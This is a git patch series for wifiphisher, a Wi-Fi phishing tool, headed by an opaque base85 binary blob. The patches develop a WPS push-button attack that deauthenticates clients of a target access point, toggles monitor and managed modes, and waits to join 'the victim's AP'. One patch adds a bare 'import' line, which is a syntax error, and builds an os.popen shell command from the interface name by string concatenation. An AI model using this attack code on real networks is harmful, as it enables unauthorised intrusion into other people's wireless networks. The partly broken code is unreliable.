+z$TcQcmol#<O=Tfhr)1`(u(o!8F2xiu6l?Fis$8D3d976M4O3RG_Ox|({*V^vZhp`w
+z!WxJxY>vCm0;GLzd{)ibW2IlNoac<`Mp@<Q8`#@O840F(>7P)&KUmXDSW(32YX42o
+zHT;b{+@nf4r}FN$M!#_}&Zl87E=cK-TyH&Qre6-_B968ShLrBFB}OBEa|z2o;?@71
+zx@UZtMyQI0RX=T7(68uh@K^3#Ee>AAF1t#XGREGIR=4oDxG>CK9m{c`_F|<eXi_hH
+zD~RPTLn1~wExHwkzy-zLVXkxA=bP{1cy{mox=opJ#D=4XWt-K;V7j-M=Pu+5w|S>H
+zG{oQXqK4K^FIl?4m#ca#=T4KOzhjT=zQrK8>(sO`xfT^BP<HCpCmJp45JE#q_|jW_
+z-#!T76&|h#iXj%T2PV!d`P!3x4C>P1)EZ^-zIkOF^-bOGI$GKCLA2^$D5W?=3mN#N
+zGHDlN7i6>Lf4_I4TRT!8Gr70Cu#QgUUwTfgNCMiJfbJz}P6lnrH&j$(T$+?4kiJO;
+z1ZLfZhBBSsnVVGAI8@beFGf|~G$-`r2-{|<z0VaLQh1z4V~99q#cqGOROs6lyiuV4
+zkA->A`!)EAn!w{<?>PLYBy^hW#F^y_ZeIZ=D`dA8>m^w{T=5s(DE$>3GTM@`Y0!O-
+zXO!L|Su-kx?}7zVs@5zoqbZzrEP7^pb@NgLi(2uO+|g+yv)n|I+h{o>;fE92C$BfO
+z8H4KcJo(2H$MAKLqD8I)6A&*}49S3?WCQZc*Slhd(?|L}shp8G$M)B}a5^}%uW;yR
+z)`g}kF6IvB%aRj+j>&N7^3G{%?)$e}U}O|!cjy4Z%d%NApk_V_`ktxymvtJG<+fa;
+zBVmjn?>nn1f-jve1r6WO)ywvY%SgGUsG4?`2`=R!(mTX3>9wlP=ZtGq-Tbpk%<Vjg
+zzCh_8WdMT$A!#VRi&-(RnE6?Bt?c>M>GSNB&J*R{Z}KM1w%&V!I74QC)GzTxLua>=
+zRvp}+kT#0V`MSkDh%mk)7o$w)3k{#zI}t2P1fk%!AMjMjdEhAZEtB0hJ;zrcYDqpk
+z!PywFW&Op{tF+`#NgAMdlRH3dQQ}WcSZC6{n_z~$j)^I#+5ha!OdA~Tco%vnw3Pw6
+z4qvQocy^}JIor|j+J2$)fB<k4I$O#1O*XAJCS;n~F8!Ee$wBo9qI~@4`(fO25Avl@
+zd!(EXR#26F_}zKkX_A5J5?%*$b#bcaH1m)~cnw*?4{MnhjS4k}QFBpR^?E{+a~KC!
+z5}iTYqW&{oYs7s-fIfPqF9e^ITbrLr2zAb$N&oSDN#u3%I?2MjH4_1)5Y|oqEav7V
+zhanFiHHCflUe7EuFc3JK{#IF<9BHA+T{D)|kuCF_BENMylcQtrRN1MT#Nd!P2}_6+
+zIpyWyv-_e^R|+)<6U!r5!9E!$y0v&+i48yZGbB);RuFxkOT+0NH$d%3B25ypX+3}W
+zysGJFY%T00izRPtuD(Jr!&P#_k5-?#3iR05nt6loZ(od|SV3#N&AKtK0XWvtV_bgk
+z%KFNFece9L2p_;9uIIyYk4oV^vsr(ob(kXBM+ExdN3(4y^x{*s8F(U6*<waCo-ah+
+z=64Et$xP(mxK2YiK!_`2Tu*O=YV?PAuSRN!p*i`!Zi8>65Cfo2ew<8EAUGA2eCX6Q
+zbO;DMz8oIViJfQ&9j6cItlF;ojisUMuftFQrNDV8%N?`RP}p>uQY5Z@+M#a#J1n-I
+zfBi~FEs?~;_eef}LHXl~SHtmv|7=VNumC-gHD1DXCZXe=Zm}@X7uGz8#hGQxQ`yjA
+zTd1GVLQ}(uJUJ~MLK{93UvbT3jf+v5&hiUW%k(193h1ey;D{U`k)D!YHfeFnZc+&8
+z9hq}peNkH*!>&Eh9hwl5q;*3XUjdxw<6=rOvH!fR0F2%g-W5y*@k_?hLY`s}d(g-K
+zqm?NZV|*Muc!)nv!b@_;$rDURWc!M<=*bk|PpsJ8(P2)5`fx`G<V5^D{*!h7YeEIk
+zVz@be?CZ<pzUNl_ToBDn1Hg^>o3gv0+H#5Cuj;WBxnu$m(7+>gehM7T!mAl^;UuGQ
+zcRlpU5XxrAsfG(CryfNLRVn4|CRj}6)c&U?<^`OS2@7~@xm+Ow<$91SKpW@pzE+}7
+zct^4y)|vsZ2udd!Q?YHnZ|hlbeX<oULi=(2$GAN8!skllG-V&Zg%^Q09Q+pJ9RW>`
+zI>?TTP52ZUcK4rP2%8&@wq~U;GrEL{Xm+IF34jFRF*cAT-pvMoF@9`3`9-?SF}259
+zAxIidLH{dU(?aLdXCq4!UGkg;AJ<-tdThn-|9<lRRPhqV2=|n8<8Wb9$yGcAH7<b;
+zwIQ6D9F-VtxR2>0P@X0{o5NyjDQZ)(W##=65x&L;Gn&+4G1(Y5Ms%#>kIWvUY3t+@
+zuf6M&)!MSuupi=<HW&(?vMYH>gvtx$a~z20)kJ0F-Mv*Prcf_2-kU%mJkwoyZZXQ&
+zjEJ`|q^fcaYdy}25b<uUEqIbdcx-sZXs9YCEwVD!(zgb;-FxJ>M!dsYd{pL@3S2HT
+zN2gMrPWmFterc)vm>QoHfNe)aKJz~59~&t8_~|10*8Ei4%wz|0c*B(kS-}LdeJ9~~
+z2E)W3hhjP6lWll7$v5}_dr@s-<Pjf+fU=<=wosR(WzC}OUgKBr0Zo6Qv8nmBpReoo
+zuDY{(KPhuAt!}f#mXlp4K2jUpnG%Z=ip3yfaNsWF*SJJ&o~8<-ihCoaDTyICKRX>H
+zlw69%B_s`8>oYU%FVuN_jXsqky_+l-ikQg5ztx}X1CyOE=ce1Xe=7-+O?9|Iod)qY
+za%6(*NRUr`T}$%Smy_}(8XN1ZeF>LOje)<^_dVEmV5n=xjR?7EoTApk+XlO#)Fp3<
+z)NG6w&`bFjoc71yI(h|3xCUSWBEg0yud)|6D0$*~iNYUATzum0AOt<E)4+RMRP&)}
+zCvne@?|o|7f(_tx>ddrOg=OY=;U>j<5Fkmj1et!P3C@4a5W5>4zEKbul&oK&<o+qM
+zv{?6hXjw`(Z(O}oh0>lr5L}tF8>fUJW@7g@qO?Nk<l^Z>fsS1eA;H(RpDXxfOH*4j
+zI7D_G$KqMD>v$va!A8y~d7N+N0FUc|WNTt&(&$=y(Q7y1uQ=pE_8g?w#gB)qFZOry
+z4bRRH#?}LJo;lS<e-jgJP<DW?-drD(!O-~?%*+W@eC^}sbEPLs7&N&RCu1ej`7}Zc
+z^W2|Bj=@o+&f?Ksznql&ed6UZ<NcMlVg6nq6wZk=*FSb-u~4TwqDAsM`jvS7BjedF
+z*fCqgn%)PC)hrjY$P#6d3<(;?^^n%k!L``5`^Gma$CH2U1TpILs!N+D+b0KMV+Fjc
+zkY{U5b)HgiOSS#;d~|=u4VN#yGGPK=($O;s-)yUHbi36M{c()`v2L}<pl-ZdxjO03
+zquyT(;KYmEj^6(vvg!mOVCzl4tLsVDhXemBAqPET{$6?Q4S?q_V<evGmz9{(OCOTt
+z$4YiQz8OhR%8a_g1bB5j53IgfDT_0|XqLEr#-|KC34O60!$LZqtS~{Q@momNr*~H5
+zHXLTebik}FM1-tLhnULgA7d^~oO!ChmqDG`{^vHF(YFqIB>%A@HZ2@xKZca_YAgHC
+zmC$R^IElZC&eFb!7dQ`&i$|B~%KJn6#38nD$(JNtfUKba=JGpVY-{z5+>F_Y)QyNP
+zTU|hGu_A!`s?34qE`N#nvx2%NNpAUYsU$%28U<+{0GY3*(#(X2oFdhLm5JfneNX^d
+z{26LcL4$|M5B85&!!0fn5>04Ry9&UxnW#pU1<XD0Oq2p9V%EayM?KuWKUT!-4lO3L
+zu4l`k0{wUee;3>+x3gQLR487qDMRWP58rxn@(#T9RX{>ZgB{bbB(<A*dxmnuA@h5e
+z>qf6Rf6}mlJ6}O%_(=mH`4)zzzUrW^zOw+0*7S7WQ2#GbH?3wq1=9#};2?QyynHJm
+zaar5y<2Mc9g3)^040m&X==!Us250!%W4{1xlEjyPvf>8Fw#@LA|HJsW^3-3v*SXkU
+zRn3^nxYbl3WkL(Hn-%9Rv8%Ujmmn1<WUQ`02n)`bT3@YtS*^?KY+hy8jCC{dDrk&}
+zgh^P@zHF<zaq4v9S${s6N}U5#e5MNHU1XR_e0Tcpthk1lnws&njCy((l@-G01=P>W
+zJ9PDsaGa`<9E4M5g;!H&FEX0s)Bnsh(O|4E34>uo|HUCe(C41Mk6tpDS!QmA_}F73
+znRqIxrNP7$p7p0~{jySzeGWt^r(gz;g;BrTOYl$<<(0+T9i6dE)o6^g@<+T|>Q2ZU
+zt5<Bm&^dbZCE(}GhXkNgu}nlZ&q!V_6>?Wt`=mW$st+vz!qX&)Fx+f66L_Uk8)vc7
+zSHFpE=iN!mbMxCNz8Do-_Q--;-wo&kQnh-SR^j_r%<pYbh<EhMhr3G1Yh4#m01qXx
+z%TTlwngfni)$pm}*9}dVo|8zQFM>q***EEi-!7)=p5Qt*$?4iREA%VpY3i$Rlawa$
+zN}ekNsq+QUZKQCWe<D9(Fi5Y7mja)alaFC&J&r$-&pP^U2eE4PCRvcqfS&OY|6HI9
+zTIB#j-B$I|t<@&2s})iU^(^yXST12>jhbxdcSBv=W!5qW@`%?=mNqrAVUa0&>Jl|%
+z?9`AE=7!%Zf5W|qN7H39$PTG?w*jvY1Jw2GF)!E=_;{~4AD|bLFX%Y&F6|}gE`-Zj
+z*WP0`V3gVzA6codm=X6G7ujJo+0j?B<nr#CM`)ZcTj5>oE{Pv04Rf6wRms=o&h%OJ
+zqEjuagchOfuz>>-7vzlqfD6LsASyxeCt=}+?hTFzQj}-_t@B)+P%K3jvEIeT<9gqM
+zvetmW`GbX_bcH%<G(!&4F57%&472cQut;|!<h40~F^U4K*3bQMcQ+s4zmE;OdyJIG
+zy1GF1?5xP>gV6*U#thb;REhMj-bz!SZO!_)#{a$Su~)-qatn;6$7Kj3G-U^GEfnE_
+zFra8Qvgv8|!QPSL*7`2&r&t%=?OjifK~Qf}Gjv|$V8~T8m@?Dq?IN?dFPc{sz7IS6
+z`5ONI$rSupbUkzaH%6;`1BKEnWK_xch?@^P{r#>DqpP%dZftZ<wqO7g(gzfgy2dnd
+ziv>u=X5k_FH5DbREeS!#KXbKbqh@Ab(8~rWc6I3Q`2U;wx}kI7ibkrp;*^{Z?dO7Q
+zKzMUEZF9SCHSF}~>)rK_*Yg={udiRBg@eQmQbDk4C_3}%CGv)g=7LdAfA3Lw?WZR3
+zVD*_Ja``T21z&yz=B5x470G~`jX9mu3Bi63>~1MNk?6*LoO4>E=u*Nc{ofY^JXNe^
+zT|1wMG%Sc<l}5U6ijHUK0fL66q>1FEo@gAW-2uWL8GL46D<9tr5rDsRJ_Pi|=uG*3
+zi&B&c1Owoyh0jDO--mmW<#ZHRW*#@mxo9w>R^@`boVW~ud8g<gyKCiUK@;BpR7v<4
+zlfjGYersIyA9fjqOE&u>nwNSAs>hooI9B(MeO!piCv#K0-yj`<@teQI0>H`Zb2hNx
+z`0FQ~YoA5hW*md(^PkswYOM1MiEo~GYo<?WVOWLV;DgbsI!*<0<kr!<MYhBt?i=@r
+zl5?@-gvKh@`BWij1nbdA)AS~E8$n85%&8hD^-aa<7UxR)T`t>uO-`(F(G$iTt6%k$
+z%WnUN;o;>TVAxu1qJ|9hp&CNPi*BN43m6g@_puBLn81ZJZ~s(iNBoUcRGKSEZ9KE;
+z$!yF~7KueN0wLDALVmHk39B3}?2z<x&V55r)<s%6k*#taR~D^qcb$}<NybZ1(&t0x
+z@t?0p(v&H1WcX076@D=PRdrL(zg(MmskPv`Nv6{_)Pwlt;D7}C=zQ5pj56ZpW=}z1
+z3v0fFHC@0eYhz6p#^lysjv9Z>)Z^B!QVSD_@*A;Kg5?Y??4b(J5Kr%qIh6h1Y)}-Z
+zm&L{XW1tU$it&G{j5&%MO1vC~-ooCDrSOe2LiF`leckPQFND5tKbfj~B3j5?N**S-
+zZCc?Wr}nTZG+ucco6$mNTPZFkB-bLd-M^tx6a)go;xC~_Hu1T2?p)!5EiKm2&$jwo
+z`^SH`a9X49U%#QPp?mdr>29j0rGZ*$u8jPHY3>+pCUqDTup#Sahss!`UN)}LP6T(&
+z=RwZ{Z0h7lY~D{dzf*70IQZE1-Qc}AR$V~yBcJ8q*!f?F8{}SFhr^|ju3PNN`oE@5
+zk-b+Y3InT46#@1W8nAY|IC8N0@u~9e+gse8(_*^zm20`!$<mT%kq(VUI>{PIkWqtS
+zvF-sz2oKmeACx^ZHOlRf(*b<y6BEsY1a12n1gr6oxVRN`TJn1?WVp~>UP0W3v#b&k
+z?zu$qX`u^HA2V)OdD^!EVKCAU{>7=?CnnM=r<FB+9}oSy>`@md0}om}IsM3Uxjw6#
+zI8*&cDOtCu?jVx<s*N&N5<O|J8W%ruJRF#AgJbvz=W|V?$9f~WB#FhAHO6Zg$X{N9
+zmB}kV`6(F<^z^)9*eOv5->;vsyc9%>OzMH_!`J;n!lraz=BmN_)*`X%s#!{VWi>YI
+zwUK&$87S-*tx@@Bm%Y9ss6&YudF5KJ`_gUIfVBglZiHjOS-B&!M}|Dc1yiVdv)+ye
+zo}u<yA9nUOszaHEumj>=HXYFW@!H7NCutSdY=+V<*bAOk;g7;p8&F4xP_IklzsBYz
+z&H^cS0LW*NMt+8J6fBf({}Pwvk6f&-BMASyBCDVLD~o6@Pwl2Hf?z}t!s4(Ldm@1&
+zfsmEcUz=XUyNu|oO)8zGJnsm=0^(|gce?Cn#qJtg*B)HU@++2mz&$F`R;qb%>34Ds
+z+novK=obbB*=m`a-t#Te)$}>3)PyQFl7k&QC3#kc#oBdoz}kj_3KT7TDgwzc;rp}v
+zD?78?+4Wgv8>e2A3BkvhY*e4wu;6<ve{su_+UN$pE<Bw_`S|ajLcf0^Xjg#p)^^IC
+zOPQDteAz_|(X9_<Alg4mO&`{{W+|3^#^kEsZbZDZ=Nb{rwz=9X=W)8=0pyPww?zD_
+z6oWf#!^Uxh`T`Co>FNtN6>=z;uzLI@Vrt-jDjcd|cHSBXXXeiIZ}04KN7hMwomWil
+zfD==$i-~=Q45}%rue`N%WzE7L{8<ZdHeN#z>oiywL?O0waK?Y1n5tv;z_3*<v}b%E
+zn>T2@k8%F9gTGbqH`M|Ogv|b)gG!I><GG{I%b$#AVNO{g*zibYOVp08_wUGB>j^bL
+zZy$8VjyBM$DnLivnX#drlw5fPa+vGFrwWL5hQmYDUo0E{d@Zmhs=eI&!0Q$~*RRP2
+zi`YTn-m7!k->dO`gk+-8$$_WYNz_`iVp=>6(t)@BWA@*Z>ly?4yEYIaxX|Or9lfFv
+zcm4|!1_lzO)*?%$JC4x!tF^76Uw>LI<;#Bbd%VTc$`K|+s<IpXN&3Rs5>)8Lkas5z
+zug-6;5ON$uTWv8<wG}PEh#ZO0m2whGj3_e{8-(c9H#-8jW4J@XF8%RdWq9R8sn2)Y
+z%utG9?(D3I8Fmv-9kXxMIu$NbPXZ;gyow2n#AntaWqh7HUy0ra@z1BvPSBTVH)>!d
+zLm>l&XwxwZjy}V-$MnDA61<8m9!PXV1_hp!zCM;Yi8s>R5cTNk`9RRwrnf(??wM=R
+zJkDM*lhB28`DXu_Q;^>Nsz)?>x{kSi>%O4tnl^StcQ83ci|RRy`Wzd*NS@~92mft}
+z0#U|-Sym4d;WW^_wBa4fPA(`9@a*SiT5C&6*NN1pUI7Kxw0F!L##x|o!xGWmckQo!
+z6Zl30@h;G;CM?dyBN1>9vkwn(6WAARmk7d(Ic|C;ky`(Puk11OX(LzI?t2|?X+v-;
+zrdO5hZeJ4G)$q?@{S2gs{K(o_XyBl?*rfn%WR9Jt27Zsy^^OkbT&GHs|2@NSMb<C&
+z^EIF^0kO=BjkX|*;|@Z*eIhigI&)Z}H8c`;la)G^o>G%-K>QCE5?KhI?2}5l^o%Dd
+z_?wLIQD^#=9Gfwqjv4{o_EVT(u4_CN-eO7;yk;~#1{Kiiimy2)0c}X4Q>CEj<w+AZ
+z?Lj6oe@U$AkX!q7qb<=wOMF->VNdXa>~#|Q)MBA+iQF*3munOe4C5)OjiLlM)3Y%0
+z8;w!s+fnE}LeXHD3GHg&xrTR=AkA{#c1fVoCC%vN2CC7jm#`?d_trxb_xfunMjMLb
+zbk6@~qa9UI^^T4!6*4v#lsqUQb*@u@`%m1>rpom<WqW2Kjv%=*HPdcqhi~OAk39y>
+ze_J0t9kF?4omRhRpdHI;yyRZa$nmApgG^!=B7yNoV(0369h##st8B@X=2Kki^3*WH
+z-0I^0JBTj=Zazp1d}eKr8(?l9EcZfmclRE9`udKsO=P8ieNtwr_pkS~#*YiVyMh(V
+zpYNk&In)0gI6yH3NTL=c$Kt~I^;&AW>@t?<I}>6KIs=?Q5Ykcl&)7&}l<n7i<j{Vi
+z=p}5*iS>sl%9~^BZT{(qMDd-c)B+6_W+@EJIq$!ajVs_8)PrTFF|~4!AO4;LSmUdB
+zDOgb1C?7;9eD~k8+-a@XZwa&7x2q3p#X9ncXZYJ>6#sv=crqUimSI0?wMpsj2hx8y
+zaBuRFuw+}L%?2g+|7Te;C@Z|FymG^eh|JD5@<%5CV~25Kj-B7N#4Lxwndf}MHBI6W
+z&_#t%O{y<e9G0t&AA#@~rAB*T%`?y37iZgI58Dbam}d(yTaeq?2&$;6BB6IsbKWBy
+zZM7jPl+lmru7*-@^a)sqs6~^tdhT4B6M!d_6v*`yP*s3s2|ZHt+>AorkM}%mC^S!W
+zP~S{tjlY?{u}DR~2E#N2<|wc5_XnSYbqz}o;q2I;(9lX*C?A%LsT0SCw#rV&y{~fE
+z$i!(u!feTFD=FH`SkxacN++yRat$r#)$c3NAaj{a=yueDn=(qDg}=@{|8>!)dfmOQ
+zw=#wpH4})kBJ1xS$$U%r<<DFtX}<aZR_jg!Pqw58Wd!O|9%d0OI}OCA=4P7-oth9p
+z#uqk^V~#!lWmJ#!<yd%$t@CfIyyTP&ii69?P?JZPU3^`4i@n5QuSPJsa2eK^FS#pJ
+ze|UV-M2iA)ZEhcrKUuqDwUS=l%6mP44yjIk1%bN#s8W%-sm+Q6eKqL3^KO>F3MFQp
+zs#z9vJ5jIw(14_f-N+kD$lexBl)BZ0F)(@$9J0Htm!OOvUwFP0@g3Fcs#R1g_z#xN
+zyg3|SC4gG1trNvtiPC%jmK{NacKvs@7<CBh#6yOh+9BS3RW&kMnK47m$%hE%IRuz2
+zcKOjfL^@zgmtNrh9XU>HOAA;k>ryKnUqWqv=<|KaLvR4@v{@tH3(_*3txsK0elx*>
+zW`v=UhaS*laA?25hE5cNk2mrc*-4%k%cZX4<tB^it674=9;<qs`RUM~nV%XOCZdS6
+z<*jsVo>nZXa*&!~zH?1gu)DTvmK4#z?CuoP5jn>P-;$wmCf>{A;;3>ZT<+DuQlHYz
+zp&pCh*Cs#V7XEBkl7Bhq#Nk_ol>X83UkdntRXcQV`M>bcQ1rLsBBfhmIU{86_8f3Q
+z{}k@?{>crm>u)ZC9{D!4YONI{;yhIfvLrPaho1aED<2uhpPT3;hBJJlImE{Hxo4m2
+zqL?o;Y4bcZz=wO6LZ<J5M+oMhJYwh>;TIRL_dx$B?4~-~5M%z4fF_9t?i(JaYdliP
+z`FgSq5@}?cOd8}?eX-SObT;Z43-X(n^Af(MVS>i|n*cwhKLNK09f>S;tKM5!b=@gx
+zYHRw>zb~QlIA07#op45szndEvE0PeUyp2w;1YaR9JrxZjPU+NZ)HuVt(hT@DRb~cw
+zFj}_Q4tlTL|9VN$`eDb<@e|X<{CMB8Ga|as_Xjxm>YH<l-73$JqEIKu2%S6^gRGGo
+zazZ|rqovWObHBMOr8ZLJEGF+A2D~$iNu*t_L#pYONu%H7-(Q4vcXysE+77Qerzi7s
+z5nc;}sXgIp3qB&w2vvB9gY%NG?1LSL@_bcL)RE86xOPH_jAA`UhtWBugep8tH&-Ex
+z@<fG!@9ux*(G-@JIZc<4he_85RSF~+Eoat+m}bJuA4=+sW4@WQ9M%;a@lB_-pmK$C
+zl?axXkVNA^XQzH9KnD$j)n?g$x!6~H(cq})9?y9CS$ZlK=?c5`f`?+l44J6TjMLH@
+zr(zYJjaRWhtuNNVOM3L}^DIur*aPMG>`<`rtmGo19ng(?0fiZHpyjh1NWbk@4etJB
+zZN~lV*02iFhk9k$`Zc%;02p2m{{>*r%e}4jVmXh*5|~p}y5xaNM8`FyB8kbe?90i!
+z@ugD}Qd|q)YyU*mT^||kN{W`J$!56eH?x;R-CHCa2TOD$i}jpO#sRANYZ4U&bk5j3
+zqtc|hA#8xhV3+PX)++rtdPe2>$1e-xJpMRC!!6#mF7rSAI?xfMGS*P@)1P8xuj+kG
+zi#`-<OLqiXDQ$Ta5Apa@{^M<NvskL@(98SywWa@g*&B8RL(K2WMT;w-n;B5g&aHXZ
+z;{WaA{kg5AL<x!&eXbqGI`g%5N7QmKSt;JJoszjt<{P+H-OGI5s^bHrx%N>!<Nw<S
+zz74&H)m?Fy3eOuH8(qT+Gc%zO&4+&D?cmT8*fjYi1DFGoYkx~UfF4qn<@khL{&?2B
+zc6W(Qp9IwH$VNf|dUT)JFtW3dOxMqmgdr3aqX}-453fY-DzH?--VGxEi>%9_bqn{S
+s4wvMPZ}A{^MVrFjaV*%1BzKbc#LA8hx*1ew@c{a!s;sG0^Av{oAMR#q2mk;8
+
+literal 0
+HcmV?d00001
+
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 53cdcef5..8a28eac2 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -748,11 +748,13 @@ def start(self):
+                     "target_bssid":ap_mac, "ap_iface":ap_iface}
+             needs = manage_attack.provide()
+             provide = []
+-            for key, value in might :
++            l = open("/tmp/log.tmp", "w")
++            for key, value in might.iteritems() :
+                 for need in needs :
+                     if key == need :
+-                        provide.append(value)
+-
++                        provide.append(might[key])
++            l.write(str(needs)+"\n"+str(provide))
++            l.close()
+             manage_attack.run(provide)
+ 
+         # Main loop.
+
+From 9d10447f3e2f002eaec3b7f253f3c0f41a6da92e Mon Sep 17 00:00:00 2001
+From: splinter <splint@protonmail.com>
+Date: Thu, 23 Mar 2017 22:15:38 +0100
+Subject: [PATCH 5/7] Adding some comments
+
+---
+ wifiphisher/common/attacks.py | 14 +++++++++-----
+ wifiphisher/pywifiphisher.py  |  3 ---
+ 2 files changed, 9 insertions(+), 8 deletions(-)
+
+diff --git a/wifiphisher/common/attacks.py b/wifiphisher/common/attacks.py
+index 76268864..693ea2fa 100644
+--- a/wifiphisher/common/attacks.py
++++ b/wifiphisher/common/attacks.py
+@@ -113,7 +113,7 @@ def start(self):
+         self.going = True
+         while self.going : #just stay here until going != True
+             continue
+-        self.tm.join()  #stop the timer
++        self.check.join()  #stop the checking if connected
+         self.listener.join()  #stop the listener
+ 
+     def wpa_setup(self):
+@@ -144,17 +144,18 @@ def start_listen(self):
+         self.stop_deauth() #Stopping the deauth
+         time.sleep(7) #give some time to the AP to come back
+ 
+-        self.tm = threading.Thread(target=self.check_if_connected)
++        self.check = threading.Thread(target=self.check_if_connected)
+         cli = subprocess.Popen(self.wpa_cli, shell=True, stdout=subprocess.PIPE, \
+                                 stdin=subprocess.PIPE, stderr=subprocess.PIPE) #start the wps listener
+-        self.tm.start() #start checking if we are connected
++        self.check.start() #start checking if we are connected
+ 
+     def stop_deauth(self):
+ 
+         """
+         Stop deauthenticating
+         """
+-
++        #TODO : WE NEED TO CHANGE THE IFACE TO managed IN ORDER TO CONNECTED
++        #TO THE VICTIM'S AP
+         self.deauth.stop_deauthentication()
+ 
+     def deauth_rest(self):
+@@ -219,7 +220,10 @@ def check_ip(self):
+         :return: False or the ip we got
+         :rtype: bool or string
+         """
+-
++        #TODO : THIS IS NOT THE RIGHT WAY BECAUSE THE DEAUTH iface
++        #WILL STILL BE CONNECTED WITH THE FAKE IP, SO IF WE WANNA USE
++        #THIS METHOD WE NEED TO FIRST DISCONNECT FROM THE FAKE ONE FIRST
++        #AND ALSO CHECK THAT WE ARE CONNECTED TO THE RIGHT ONE ( ROUTE IS ENOUGH )
+         s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+         while 1:
+             try :
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 8a28eac2..a2349e8a 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -748,13 +748,10 @@ def start(self):
+                     "target_bssid":ap_mac, "ap_iface":ap_iface}
+             needs = manage_attack.provide()
+             provide = []
+-            l = open("/tmp/log.tmp", "w")
+             for key, value in might.iteritems() :
+                 for need in needs :
+                     if key == need :
+                         provide.append(might[key])
+-            l.write(str(needs)+"\n"+str(provide))
+-            l.close()
+             manage_attack.run(provide)
+ 
+         # Main loop.
+
+From 571e68495150a7c0797ef9f50dd0d994543ed5f6 Mon Sep 17 00:00:00 2001
+From: splinter <splint@protonmail.com>
+Date: Mon, 27 Mar 2017 16:22:36 +0200
+Subject: [PATCH 6/7] Adding iface mode switch and AttackError()
+
+---
+ wifiphisher/common/attacks.py | 99 +++++++++++++++++++----------------
+ wifiphisher/pywifiphisher.py  |  2 +-
+ 2 files changed, 54 insertions(+), 47 deletions(-)
+
+diff --git a/wifiphisher/common/attacks.py b/wifiphisher/common/attacks.py
+index 693ea2fa..50ce6aa7 100644
+--- a/wifiphisher/common/attacks.py
++++ b/wifiphisher/common/attacks.py
+@@ -1,4 +1,5 @@
+ from wifiphisher.common.constants import *
++import
+ import time, threading, socket, fcntl, struct, subprocess
+ 
+ 
+@@ -53,7 +54,7 @@ def provide(self):
+             #pay attention to this order when you create an attack because this is the
+             #the order that you're gonna recieve as parameter in your attack.
+             #see WPS_PBC as example
+-            self.needs = ["deauth-object", "deauth_iface", "target_bssid"]
++            self.needs = ["deauth-object", "deauth_iface", "target_bssid", "network_manager"]
+ 
+         return self.needs
+ 
+@@ -97,7 +98,7 @@ def __init__(self, needs, log_file):
+         Taking self.bssid, self.iface and self.deauth from Load()
+         """
+ 
+-        self.deauth, self.iface, self.bssid = needs[0], needs[1], needs[2]
++        self.deauth, self.iface, self.bssid, self.network_manager = needs[0], needs[1], needs[2], needs[3]
+         self.conf_dir = "/etc/wpa_supplicant.conf"
+         self.log_file = log_file
+ 
+@@ -129,8 +130,8 @@ def wpa_setup(self):
+ 
+         """Launching the commands"""
+ 
+-        subprocess.Popen([sup], shell=True)
+-        subprocess.Popen([wpa_set], shell=True)
++        subprocess.Popen([sup], shell=False)
++        subprocess.Popen([wpa_set], shell=False)
+ 
+     def start_listen(self):
+ 
+@@ -145,8 +146,7 @@ def start_listen(self):
+         time.sleep(7) #give some time to the AP to come back
+ 
+         self.check = threading.Thread(target=self.check_if_connected)
+-        cli = subprocess.Popen(self.wpa_cli, shell=True, stdout=subprocess.PIPE, \
+-                                stdin=subprocess.PIPE, stderr=subprocess.PIPE) #start the wps listener
++        cli = subprocess.Popen(self.wpa_cli, shell=False) #start the wps listener
+         self.check.start() #start checking if we are connected
+ 
+     def stop_deauth(self):
+@@ -154,8 +154,8 @@ def stop_deauth(self):
+         """
+         Stop deauthenticating
+         """
+-        #TODO : WE NEED TO CHANGE THE IFACE TO managed IN ORDER TO CONNECTED
+-        #TO THE VICTIM'S AP
++
++        self.network_manager.set_interface_mode(self.iface, "managed")
+         self.deauth.stop_deauthentication()
+ 
+     def deauth_rest(self):
+@@ -164,6 +164,7 @@ def deauth_rest(self):
+         Restart the deauthentication
+         """
+ 
++        self.network_manager.set_interface_mode(self.iface, "monitor")
+         self.deauth.deauthenticate()
+ 
+     def iface_up(self):
+@@ -182,34 +183,13 @@ def check_if_connected(self):
+         """
+ 
+         while 1:
+-            ip = self.check_ip() #check if we got an ip from the AP
+-            if not ip:
++            conn = self.check_ap() #check if we got an ip from the AP
++            if not conn:
+                 time.sleep(1)
+             else :
+                 self.done()
+ 
+-    #def timer(self):
+-
+-    #    """
+-    #    This timer counts how many seconds passed
+-    #    from the start point, it checks if it's been more
+-    #    than two mins and if we are connected to the
+-    #    victim's AP.
+-    #    If it's been 2 mins or more stop everything.
+-    #    """
+-
+-    #    secs = 0
+-    #    while secs < 120 : #while it's been less than 2mins
+-    #        ip = self.check_ip() #check if we got an ip from the AP
+-    #        if not ip:
+-    #            time.sleep(1)
+-    #            secs += 1.2
+-    #        else :
+-    #            self.done() #if we did we're done
+-    #    self.stop() #it's been more than 2mins
+-
+-
+-    def check_ip(self):
++    def check_ap(self):
+ 
+         """
+         Returns the ip that we got or a False if
+@@ -217,22 +197,27 @@ def check_ip(self):
+ 
+         :param self: A WPS_PBC object
+         :type self: WPS_PBC
+-        :return: False or the ip we got
+-        :rtype: bool or string
++        :return: True : Got an IP and connected to the right AP
++                 False : Didn't get an IP or wrong AP ( XD )
++        :rtype: bool
+         """
+-        #TODO : THIS IS NOT THE RIGHT WAY BECAUSE THE DEAUTH iface
+-        #WILL STILL BE CONNECTED WITH THE FAKE IP, SO IF WE WANNA USE
+-        #THIS METHOD WE NEED TO FIRST DISCONNECT FROM THE FAKE ONE FIRST
+-        #AND ALSO CHECK THAT WE ARE CONNECTED TO THE RIGHT ONE ( ROUTE IS ENOUGH )
++
+         s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+         while 1:
+             try :
+-                ip = socket.inet_ntoa(fcntl.ioctl(
++                ip = socket.inet_ntoa(fcntl.ioctl( #checking if we got an ip from the target AP
+                     s.fileno(),
+                     0x8915,
+                     struct.pack('256s', self.iface[:15])
+                 )[20:24])
+-                break
++                #check the identity of the AP we are connected to
++                conn_ap = (os.popen("iwconfig "+self.iface+" 2> /dev/null | awk -F\Access"
++                                    "'{print $2}'").read()).strip("Point: \n")
++                if conn_ap == self.bssid :
++                    break
++                else :
++                    self.error = "WPS is now connected, but to the wrong AP. AP connected : "+conn_ap
